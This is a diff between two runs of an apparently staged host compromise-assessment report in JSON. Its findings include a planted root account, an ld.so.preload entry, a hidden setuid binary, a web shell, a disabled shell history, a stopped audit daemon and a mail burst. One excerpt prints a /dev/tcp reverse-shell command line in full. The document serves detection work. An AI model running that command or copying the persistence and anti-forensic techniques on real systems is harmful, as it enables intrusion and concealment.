@@ -4,8 +4,8 @@
  "host": {
   "name": "HOST-1-0000",
   "group": null,
-  "os": "rocky 9.8",
-  "kernel": "5.14.0-687.61.1.el9_8.x86_64"
+  "os": "rocky 9.9",
+  "kernel": "5.14.0-741.29.1.el9_9.x86_64"
  },
  "assessment": {
   "probability": 1.0,
@@ -13,8 +13,11 @@
   "prior": 0.02,
   "prior_source": "golden",
   "hygiene_and_exposure": {
-   "band": "none",
+   "band": "medium",
    "counts": {
+    "exposure": {
+     "medium": 1
+    },
     "hygiene": {
      "info": 10
     }
@@ -53,7 +56,7 @@
     "excerpts": [
      {
       "where": "accounts",
-      "text": "USER-1-0000: gid=0 home=/home/USER-1-0000 password={'status': 'shadowed'} shadow_last_change=2026-10-29 shadow_last_change_days=20755 shadow_max_days=99999 shadow_min_days=0 shadow_status=no_password shadow_warn_days=7 shell=/bin/bash uid=0"
+      "text": "USER-1-0000: gid=0 home=/home/USER-1-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_max_days=99999 shadow_min_days=0 shadow_status=no_password shadow_warn_days=7 shell=/bin/bash uid=0"
      }
     ],
     "uncertain": null,
@@ -80,7 +83,7 @@
     "excerpts": [
      {
       "where": "startup",
-      "text": "/etc/ld.so.preload: content_sha256=389a0151772aca8054c8a7ab5bdad62f134f2eb589de08d9d5605902072b4883 ctime=2026-10-29T15:51:18.146286+00:00 gid=0 inode=151345 mode=0644 mtime=2026-10-29T15:51:18.146286+00:00 size=17 uid=0"
+      "text": "/etc/ld.so.preload: content_bytes=17 content_sha256=389a0151772aca8054c8a7ab5bdad62f134f2eb589de08d9d5605902072b4883 ctime=2026-12-20T18:28:37.426474+00:00 gid=0 inode=20300 mode=0644 mtime=2026-12-20T18:28:37.426474+00:00 size=17 uid=0"
      }
     ],
     "uncertain": null,
@@ -108,7 +111,7 @@
     "excerpts": [
      {
       "where": "accounts, since the baseline",
-      "text": "added: USER-1-0000: gid=0 home=/home/USER-1-0000 password={'status': 'shadowed'} shadow_last_change=2026-10-29 shadow_last_change_days=20755 shadow_max_days=99999 shadow_min_days=0 shadow_status=no_password shadow_warn_days=7 shell=/bin/bash uid=0"
+      "text": "added: USER-1-0000: gid=0 home=/home/USER-1-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_max_days=99999 shadow_min_days=0 shadow_status=no_password shadow_warn_days=7 shell=/bin/bash uid=0"
      }
     ],
     "uncertain": null,
@@ -163,7 +166,7 @@
     "excerpts": [
      {
       "where": "unusual_files, since the baseline",
-      "text": "added: /tmp/.cc-sh: ctime=2026-10-29T15:51:18.152286+00:00 gid=0 inode=151346 kind=elf mode=4755 mtime=2026-10-29T15:51:18.150286+00:00 name_flags=['hidden'] nlink=1 place=/tmp setgid=False setuid=True sha256=ec6d007d48ef11bc47ad3f372b4b20ff2f0d4e63867e7e4cc0f1b17b19fa88b2 size=1389024 type=- uid=0"
+      "text": "added: /tmp/.cc-sh: ctime=2026-12-20T18:28:37.433474+00:00 gid=0 inode=20301 kind=elf mode=4755 mtime=2026-12-20T18:28:37.430474+00:00 name_flags=['hidden'] nlink=1 place=/tmp setgid=False setuid=True sha256=ec6d007d48ef11bc47ad3f372b4b20ff2f0d4e63867e7e4cc0f1b17b19fa88b2 size=1389024 type=- uid=0"
      }
     ],
     "uncertain": null,
@@ -190,7 +193,7 @@
     "excerpts": [
      {
       "where": "web_files, since the baseline",
-      "text": "added: /usr/share/nginx/html/cc-shell.php: ctime=2026-10-29T15:51:23.614222+00:00 gid=0 inode=265056 mode=0644 mtime=2026-10-29T15:51:23.609222+00:00 nlink=1 place=/usr/share/nginx/html setgid=False setuid=False sha256=47d73aad164dc1b31c8c28eaac43c768b5a84c462cb494a437ceda2d8b35f128 size=46 type=- uid=48"
+      "text": "added: /usr/share/nginx/html/cc-shell.php: ctime=2026-12-20T18:28:43.239468+00:00 gid=0 inode=134156 mode=0644 mtime=2026-12-20T18:28:43.233468+00:00 nlink=1 place=/usr/share/nginx/html setgid=False setuid=False sha256=47d73aad164dc1b31c8c28eaac43c768b5a84c462cb494a437ceda2d8b35f128 size=46 type=- uid=48"
      }
     ],
     "uncertain": null,
@@ -217,7 +220,7 @@
     "excerpts": [
      {
       "where": "shell_history",
-      "text": "/root/.bash_history: accounts=['root', 'operator'] ctime=2026-10-29T15:51:26.722185+00:00 gid=0 inode=151356 link_target=/dev/null mode=0777 mtime=2026-10-29T15:51:26.722185+00:00 size=9 type=l uid=0"
+      "text": "/root/.bash_history: accounts=['root', 'operator'] ctime=2026-12-20T18:28:46.328464+00:00 gid=0 inode=20310 link_target=/dev/null mode=0777 mtime=2026-12-20T18:28:46.328464+00:00 size=9 type=l uid=0"
      }
     ],
     "uncertain": null,
@@ -310,11 +313,11 @@
    "suppressed_by": null,
    "title": "A web-server account reached SMB",
    "from_host": {
-    "summary": "sleep (pid 16523, www-data, /usr/bin/sleep): connected to 127.0.0.1 port 445, established",
+    "summary": "sleep (pid 16652, www-data, /usr/bin/sleep): connected to 127.0.0.1 port 445, established",
     "entities": [
      "address:127.0.0.1",
      "account:www-data",
-     "pid:16523",
+     "pid:16652",
      "program:sleep",
      "exe:/usr/bin/sleep"
     ],
@@ -322,12 +325,12 @@
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=16523 ppid=16521 comm=sleep exe=/usr/bin/sleep cmdline=sleep 7200 uids=[994, 994, 994, 994] start_time=2026-10-29T15:51:21.320000+00:00 cwd=/root"
+      "text": "pid=16652 ppid=16650 comm=sleep exe=/usr/bin/sleep cmdline=sleep 7200 uids=[994, 994, 994, 994] start_time=2026-12-20T18:28:40.790000+00:00 cwd=/root"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:21.320000+00:00",
-    "last_seen": "2026-10-29T15:51:21.320000+00:00"
+    "first_seen": "2026-12-20T18:28:40.790000+00:00",
+    "last_seen": "2026-12-20T18:28:40.790000+00:00"
    }
   },
   {
@@ -369,22 +372,22 @@
    "suppressed_by": null,
    "title": "A process whose program was deleted",
    "from_host": {
-    "summary": "cc-sleep (pid 16482): /root/cc-sleep (deleted)",
+    "summary": "cc-sleep (pid 16611): /root/cc-sleep (deleted)",
     "entities": [
      "program:cc-sleep",
-     "pid:16482",
+     "pid:16611",
      "exe:/root/cc-sleep (deleted)"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=16482 ppid=1 comm=cc-sleep exe=/root/cc-sleep (deleted) cmdline=/root/cc-sleep 7200 uids=[0, 0, 0, 0] start_time=2026-10-29T15:51:18.120000+00:00 cwd=/root"
+      "text": "pid=16611 ppid=1 comm=cc-sleep exe=/root/cc-sleep (deleted) cmdline=/root/cc-sleep 7200 uids=[0, 0, 0, 0] start_time=2026-12-20T18:28:37.360000+00:00 cwd=/root"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:18.120000+00:00",
-    "last_seen": "2026-10-29T15:51:18.120000+00:00"
+    "first_seen": "2026-12-20T18:28:37.360000+00:00",
+    "last_seen": "2026-12-20T18:28:37.360000+00:00"
    }
   },
   {
@@ -398,22 +401,22 @@
    "suppressed_by": null,
    "title": "A shell talking to a network socket (a reverse shell)",
    "from_host": {
-    "summary": "bash (pid 16494): stdin is tcp to 127.0.0.1:4444",
+    "summary": "bash (pid 16623): stdin is tcp to 127.0.0.1:4444",
     "entities": [
      "program:bash",
-     "pid:16494",
+     "pid:16623",
      "exe:/usr/bin/bash"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=16494 ppid=1 comm=bash exe=/usr/bin/bash cmdline=bash -c exec 0<>/dev/tcp/127.0.0.1/4444 1>/dev/null 2>&1 || exit 1; while :; do sleep 3600; done uids=[0, 0, 0, 0] start_time=2026-10-29T15:51:19.670000+00:00 cwd=/root"
+      "text": "pid=16623 ppid=1 comm=bash exe=/usr/bin/bash cmdline=bash -c exec 0<>/dev/tcp/127.0.0.1/4444 1>/dev/null 2>&1 || exit 1; while :; do sleep 3600; done uids=[0, 0, 0, 0] start_time=2026-12-20T18:28:38.950000+00:00 cwd=/root"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:19.670000+00:00",
-    "last_seen": "2026-10-29T15:51:19.670000+00:00"
+    "first_seen": "2026-12-20T18:28:38.950000+00:00",
+    "last_seen": "2026-12-20T18:28:38.950000+00:00"
    }
   },
   {
@@ -518,14 +521,14 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "sh -c uname -a"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:23.041747+00:00",
-    "last_seen": "2026-10-29T15:51:23.041747+00:00"
+    "first_seen": "2026-12-20T18:28:43.021686+00:00",
+    "last_seen": "2026-12-20T18:28:43.021686+00:00"
    }
   },
   {
@@ -547,7 +550,7 @@
     "excerpts": [
      {
       "where": "unusual_files",
-      "text": "/tmp/.cc-sh: ctime=2026-10-29T15:51:18.152286+00:00 gid=0 inode=151346 kind=elf mode=4755 mtime=2026-10-29T15:51:18.150286+00:00 name_flags=['hidden'] nlink=1 place=/tmp setgid=False setuid=True sha256=ec6d007d48ef11bc47ad3f372b4b20ff2f0d4e63867e7e4cc0f1b17b19fa88b2 size=1389024 type=- uid=0"
+      "text": "/tmp/.cc-sh: ctime=2026-12-20T18:28:37.433474+00:00 gid=0 inode=20301 kind=elf mode=4755 mtime=2026-12-20T18:28:37.430474+00:00 name_flags=['hidden'] nlink=1 place=/tmp setgid=False setuid=True sha256=ec6d007d48ef11bc47ad3f372b4b20ff2f0d4e63867e7e4cc0f1b17b19fa88b2 size=1389024 type=- uid=0"
      }
     ],
     "uncertain": null,
@@ -566,13 +569,13 @@
    "suppressed_by": null,
    "title": "The audit daemon stopped, not during a shutdown",
    "from_host": {
-    "summary": "type=DAEMON_END msg=audit(1793289086.766:735): op=terminate auid=0 uid=0 ses=1 pid=16562 subj=unconfined_u:unconfined_r:unconfined_t:s0-s0:c0.c1023 res=success\\u001dAUID=\"root\" UID=\"root\"",
+    "summary": "type=DAEMON_END msg=audit(1797791326.378:8423): op=terminate auid=0 uid=0 ses=1 pid=16690 subj=unconfined_u:unconfined_r:unconfined_t:s0-s0:c0.c1023 res=success\\u001dAUID=\"root\" UID=\"root\"",
     "entities": [],
     "entities_complete": true,
     "excerpts": [],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:26+00:00",
-    "last_seen": "2026-10-29T15:51:26+00:00"
+    "first_seen": "2026-12-20T18:28:46+00:00",
+    "last_seen": "2026-12-20T18:28:46+00:00"
    }
   },
   {
@@ -594,7 +597,7 @@
     "excerpts": [
      {
       "where": "startup, since the baseline",
-      "text": "added: /etc/ld.so.preload: content_sha256=389a0151772aca8054c8a7ab5bdad62f134f2eb589de08d9d5605902072b4883 ctime=2026-10-29T15:51:18.146286+00:00 gid=0 inode=151345 mode=0644 mtime=2026-10-29T15:51:18.146286+00:00 size=17 uid=0"
+      "text": "added: /etc/ld.so.preload: content_bytes=17 content_sha256=389a0151772aca8054c8a7ab5bdad62f134f2eb589de08d9d5605902072b4883 ctime=2026-12-20T18:28:37.426474+00:00 gid=0 inode=20300 mode=0644 mtime=2026-12-20T18:28:37.426474+00:00 size=17 uid=0"
      }
     ],
     "uncertain": null,
@@ -613,22 +616,22 @@
    "suppressed_by": null,
    "title": "A process has code mapped from a scratch or home file",
    "from_host": {
-    "summary": "cc-sleep (pid 16482): /root/cc-sleep (deleted)",
+    "summary": "cc-sleep (pid 16611): /root/cc-sleep (deleted)",
     "entities": [
      "program:cc-sleep",
-     "pid:16482",
+     "pid:16611",
      "exe:/root/cc-sleep (deleted)"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=16482 ppid=1 comm=cc-sleep exe=/root/cc-sleep (deleted) cmdline=/root/cc-sleep 7200 uids=[0, 0, 0, 0] start_time=2026-10-29T15:51:18.120000+00:00 cwd=/root"
+      "text": "pid=16611 ppid=1 comm=cc-sleep exe=/root/cc-sleep (deleted) cmdline=/root/cc-sleep 7200 uids=[0, 0, 0, 0] start_time=2026-12-20T18:28:37.360000+00:00 cwd=/root"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:18.120000+00:00",
-    "last_seen": "2026-10-29T15:51:18.120000+00:00"
+    "first_seen": "2026-12-20T18:28:37.360000+00:00",
+    "last_seen": "2026-12-20T18:28:37.360000+00:00"
    }
   },
   {
@@ -650,37 +653,37 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [29/Oct/2026:15:51:23 +0000] \"GET /cc-shell.php?c=[MASKED:value] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
+      "text": "127.0.0.1 - - [20/Dec/2026:18:28:43 +0000] \"GET /cc-shell.php?c=[MASKED:value] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [29/Oct/2026:15:51:23 +0000] \"GET /cc-shell.php?c=[MASKED:value] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
+      "text": "127.0.0.1 - - [20/Dec/2026:18:28:43 +0000] \"GET /cc-shell.php?c=[MASKED:value] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [29/Oct/2026:15:51:23 +0000] \"GET /cc-shell.php?c=[MASKED:value] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
+      "text": "127.0.0.1 - - [20/Dec/2026:18:28:43 +0000] \"GET /cc-shell.php?c=[MASKED:value] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [29/Oct/2026:15:51:23 +0000] \"GET /cc-shell.php?c=[MASKED:value] HTTP/1.1\" 200 139 \"-\" \"curl/7.76.1\" \"-\""
+      "text": "127.0.0.1 - - [20/Dec/2026:18:28:43 +0000] \"GET /cc-shell.php?c=[MASKED:value] HTTP/1.1\" 200 138 \"-\" \"curl/7.76.1\" \"-\""
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [29/Oct/2026:15:51:23 +0000] \"GET /cc-shell.php?c=[MASKED:value]&f=[MASKED:exploit:traversal] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
+      "text": "127.0.0.1 - - [20/Dec/2026:18:28:43 +0000] \"GET /cc-shell.php?c=[MASKED:value]&f=[MASKED:exploit:traversal] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
      },
      {
       "text": "… and 1 more"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:23.041747+00:00",
-    "last_seen": "2026-10-29T15:51:23.041747+00:00"
+    "first_seen": "2026-12-20T18:28:43.021686+00:00",
+    "last_seen": "2026-12-20T18:28:43.021686+00:00"
    }
   },
   {
@@ -702,29 +705,29 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "sh -c id"
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "sh -c id"
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "sh -c id"
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "sh -c id"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:23.041747+00:00",
-    "last_seen": "2026-10-29T15:51:23.041747+00:00"
+    "first_seen": "2026-12-20T18:28:43.021686+00:00",
+    "last_seen": "2026-12-20T18:28:43.021686+00:00"
    }
   },
   {
@@ -746,29 +749,29 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "id"
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "id"
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "id"
      },
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "id"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:23.041747+00:00",
-    "last_seen": "2026-10-29T15:51:23.041747+00:00"
+    "first_seen": "2026-12-20T18:28:43.021686+00:00",
+    "last_seen": "2026-12-20T18:28:43.021686+00:00"
    }
   },
   {
@@ -790,14 +793,14 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:audit",
       "text": "uname -a"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:23.041747+00:00",
-    "last_seen": "2026-10-29T15:51:23.041747+00:00"
+    "first_seen": "2026-12-20T18:28:43.021686+00:00",
+    "last_seen": "2026-12-20T18:28:43.021686+00:00"
    }
   },
   {
@@ -913,7 +916,7 @@
    }
   },
   {
-   "id": "F-34",
+   "id": "F-35",
    "check": "account.log_changes",
    "variant": "created",
    "band": "medium",
@@ -930,18 +933,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:18",
+      "when": "2026-12-20T18:28:37",
       "where": "auth_journal",
       "text": "new user: name=USER-1-0000, UID=0, GID=0, home=/home/USER-1-0000, shell=/bin/bash, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:18.143068+00:00",
-    "last_seen": "2026-10-29T15:51:18.143068+00:00"
+    "first_seen": "2026-12-20T18:28:37.398785+00:00",
+    "last_seen": "2026-12-20T18:28:37.398785+00:00"
    }
   },
   {
-   "id": "F-36",
+   "id": "F-38",
    "check": "mail.domains",
    "variant": null,
    "band": "medium",
@@ -951,7 +954,7 @@
    "suppressed_by": null,
    "title": "Mail to many recipient domains never written to before",
    "from_host": {
-    "summary": "2026-10-29: 60 new domains: d0.invalid, d1.invalid, d10.invalid, d11.invalid, d12.invalid, d13.invalid, d14.invalid, d15.invalid and 52 more",
+    "summary": "2026-12-20: 60 new domains: d0.invalid, d1.invalid, d10.invalid, d11.invalid, d12.invalid, d13.invalid, d14.invalid, d15.invalid and 52 more",
     "entities": [
      "domain:d0.invalid",
      "domain:d1.invalid",
@@ -1017,41 +1020,41 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "66F6940EF6: to=<EMAIL-1-0000>, relay=none, delay=0.02, delays=0.01/0/0.01/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d1.invalid type=AAAA: Host not found)"
+      "text": "51F9720FA5: to=<EMAIL-1-0000>, relay=none, delay=0.11, delays=0.01/0.07/0.03/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d2.invalid type=AAAA: Host not found)"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "745D640EF7: to=<EMAIL-2-0000>, relay=none, delay=0.13, delays=0.01/0/0.12/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d2.invalid type=AAAA: Host not found)"
+      "text": "4A6B920FA6: to=<EMAIL-2-0000>, relay=none, delay=0.24, delays=0.07/0.15/0.03/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d1.invalid type=AAAA: Host not found)"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "830AF40EF8: to=<EMAIL-3-0000>, relay=none, delay=0.12, delays=0.01/0.06/0.06/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d3.invalid type=AAAA: Host not found)"
+      "text": "5D65920FA8: to=<EMAIL-3-0000>, relay=none, delay=0.16, delays=0.01/0.11/0.04/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d3.invalid type=AAAA: Host not found)"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "91EF440EF6: to=<EMAIL-4-0000>, relay=none, delay=0.07, delays=0/0.01/0.06/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d4.invalid type=AAAA: Host not found)"
+      "text": "7456A20FAA: to=<EMAIL-4-0000>, relay=none, delay=0.13, delays=0.01/0.06/0.07/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d5.invalid type=AAAA: Host not found)"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "A02BD40EF9: to=<EMAIL-5-0000>, relay=none, delay=0.1, delays=0.01/0/0.09/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d5.invalid type=AAAA: Host not found)"
+      "text": "6828020FA9: to=<EMAIL-5-0000>, relay=none, delay=0.19, delays=0/0.1/0.08/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d4.invalid type=AAAA: Host not found)"
      },
      {
       "text": "… and 45 more"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:30.482080+00:00",
-    "last_seen": "2026-10-29T15:51:33.169583+00:00"
+    "first_seen": "2026-12-20T18:28:50.514214+00:00",
+    "last_seen": "2026-12-20T18:28:52.800096+00:00"
    }
   },
   {
-   "id": "F-37",
+   "id": "F-39",
    "check": "mail.volume",
    "variant": "deliveries",
    "band": "medium",
@@ -1061,48 +1064,48 @@
    "suppressed_by": null,
    "title": "A sudden jump in outgoing mail",
    "from_host": {
-    "summary": "2026-10-29: 150 deliveries attempted; the baseline averaged 1.0 a day",
+    "summary": "2026-12-20: 150 deliveries attempted; the baseline averaged 1.0 a day",
     "entities": [
      "host:HOST-1-0000"
     ],
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "66F6940EF6: to=<EMAIL-1-0000>, relay=none, delay=0.02, delays=0.01/0/0.01/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d1.invalid type=AAAA: Host not found)"
+      "text": "51F9720FA5: to=<EMAIL-1-0000>, relay=none, delay=0.11, delays=0.01/0.07/0.03/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d2.invalid type=AAAA: Host not found)"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "745D640EF7: to=<EMAIL-2-0000>, relay=none, delay=0.13, delays=0.01/0/0.12/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d2.invalid type=AAAA: Host not found)"
+      "text": "4A6B920FA6: to=<EMAIL-2-0000>, relay=none, delay=0.24, delays=0.07/0.15/0.03/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d1.invalid type=AAAA: Host not found)"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "830AF40EF8: to=<EMAIL-3-0000>, relay=none, delay=0.12, delays=0.01/0.06/0.06/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d3.invalid type=AAAA: Host not found)"
+      "text": "5D65920FA8: to=<EMAIL-3-0000>, relay=none, delay=0.16, delays=0.01/0.11/0.04/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d3.invalid type=AAAA: Host not found)"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "91EF440EF6: to=<EMAIL-4-0000>, relay=none, delay=0.07, delays=0/0.01/0.06/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d4.invalid type=AAAA: Host not found)"
+      "text": "7456A20FAA: to=<EMAIL-4-0000>, relay=none, delay=0.13, delays=0.01/0.06/0.07/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d5.invalid type=AAAA: Host not found)"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "A02BD40EF9: to=<EMAIL-5-0000>, relay=none, delay=0.1, delays=0.01/0/0.09/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d5.invalid type=AAAA: Host not found)"
+      "text": "6828020FA9: to=<EMAIL-5-0000>, relay=none, delay=0.19, delays=0/0.1/0.08/0, dsn=5.4.4, status=bounced (Host or domain name not found. Name service error for name=d4.invalid type=AAAA: Host not found)"
      },
      {
       "text": "… and 45 more"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:30.482080+00:00",
-    "last_seen": "2026-10-29T15:51:36.469720+00:00"
+    "first_seen": "2026-12-20T18:28:50.514214+00:00",
+    "last_seen": "2026-12-20T18:28:55.976416+00:00"
    }
   },
   {
-   "id": "F-38",
+   "id": "F-40",
    "check": "mail.web_user",
    "variant": null,
    "band": "medium",
@@ -1119,41 +1122,41 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "66F6940EF6: uid=994 from=<h:707c3e5108b5>"
+      "text": "4A6B920FA6: uid=994 from=<h:440b8dceaf2f>"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "745D640EF7: uid=994 from=<h:707c3e5108b5>"
+      "text": "51F9720FA5: uid=994 from=<h:440b8dceaf2f>"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "830AF40EF8: uid=994 from=<h:707c3e5108b5>"
+      "text": "5D65920FA8: uid=994 from=<h:440b8dceaf2f>"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "91EF440EF6: uid=994 from=<h:707c3e5108b5>"
+      "text": "6828020FA9: uid=994 from=<h:440b8dceaf2f>"
      },
      {
-      "when": "2026-10-29T15:51:30",
+      "when": "2026-12-20T18:28:50",
       "where": "mail_journal",
-      "text": "A02BD40EF9: uid=994 from=<h:707c3e5108b5>"
+      "text": "7456A20FAA: uid=994 from=<h:440b8dceaf2f>"
      },
      {
       "text": "… and 45 more"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:30.463785+00:00",
-    "last_seen": "2026-10-29T15:51:36.465528+00:00"
+    "first_seen": "2026-12-20T18:28:50.326814+00:00",
+    "last_seen": "2026-12-20T18:28:55.972709+00:00"
    }
   },
   {
-   "id": "F-39",
+   "id": "F-41",
    "check": "net.config",
    "variant": "file",
    "band": "medium",
@@ -1171,7 +1174,7 @@
     "excerpts": [
      {
       "where": "network_files, since the baseline",
-      "text": "changed: /etc/hosts: content_sha256: 498f494232085ec83303a2bc6f04bea840c2b210fbbeda31a46a6e5674d4fc0e → ce2401488993bafe59f819a3ffcd7e972096caae2bc71df05fcaa05731b1e80f; ctime: 2026-10-28T11:07:28.693151+00:00 → 2026-10-29T15:51:21.575246+00:00; mtime: 2020-06-23T06:11:43+00:00 → 2026-10-29T15:51:21.575246+00:00; size: 158 → 182"
+      "text": "changed: /etc/hosts: content_bytes: 158 → 182; content_sha256: 498f494232085ec83303a2bc6f04bea840c2b210fbbeda31a46a6e5674d4fc0e → ce2401488993bafe59f819a3ffcd7e972096caae2bc71df05fcaa05731b1e80f; ctime: 2026-12-07T06:13:53.672129+00:00 → 2026-12-20T18:28:41.197470+00:00; mtime: 2020-06-23T06:11:43+00:00 → 2026-12-20T18:28:41.197470+00:00; size: 158 → 182"
      }
     ],
     "uncertain": null,
@@ -1180,7 +1183,7 @@
    }
   },
   {
-   "id": "F-40",
+   "id": "F-42",
    "check": "net.metadata",
    "variant": null,
    "band": "medium",
@@ -1190,11 +1193,11 @@
    "suppressed_by": null,
    "title": "A program other than the cloud agent reached the metadata address",
    "from_host": {
-    "summary": "sleep (pid 16505, root, /usr/bin/sleep): connected to IP-1-0000 port 80, established",
+    "summary": "sleep (pid 16634, root, /usr/bin/sleep): connected to IP-1-0000 port 80, established",
     "entities": [
      "address:IP-1-0000",
      "account:root",
-     "pid:16505",
+     "pid:16634",
      "program:sleep",
      "exe:/usr/bin/sleep"
     ],
@@ -1202,16 +1205,16 @@
     "excerpts": [
      {
       "where": "running process",
